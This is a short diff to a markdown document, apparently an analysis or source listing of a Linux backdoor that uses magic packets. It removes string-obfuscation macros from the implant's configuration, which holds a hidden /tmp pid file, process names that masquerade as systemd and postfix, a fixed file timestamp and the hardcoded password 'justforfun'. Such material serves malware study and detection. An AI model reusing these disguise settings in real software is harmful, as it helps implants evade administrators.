@@ -32,11 +32,11 @@ struct magic_packet {
 
 ## Configuration
 ```c
-#define PID_PATH MDK_PRNG_XOR_OBFA("/tmp/.bpf.pid").c_str()
+#define PID_PATH "/tmp/.bpf.pid"
 #define FILE_AM_TIME 1225394236
-#define PROCESS_NAME MDK_PRNG_XOR_OBFA("/usr/lib/systemd/systemd")
-#define FORK_PROCESS_NAME MDK_PRNG_XOR_OBFA("/usr/libexec/postfix/master")
-#define PASSWORD MDK_PRNG_XOR_OBFA("justforfun")
+#define PROCESS_NAME "/usr/lib/systemd/systemd"
+#define FORK_PROCESS_NAME "/usr/libexec/postfix/master"
+#define PASSWORD "justforfun"
 #define MAX_CMD_LEN 1024
 ```
 
